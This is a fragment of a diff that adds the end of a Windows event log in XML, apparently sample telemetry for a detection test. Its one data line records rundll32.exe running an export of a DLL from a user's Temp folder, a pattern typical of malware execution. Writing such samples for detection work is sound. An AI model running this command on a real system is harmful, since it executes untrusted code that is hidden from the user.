+      <Data Name="CommandLine">rundll32.exe C:\Users\mchen\AppData\Local\Temp\mod_helper.dll,EntryPoint</Data>
+    </EventData>
+  </Event>
+</Events>
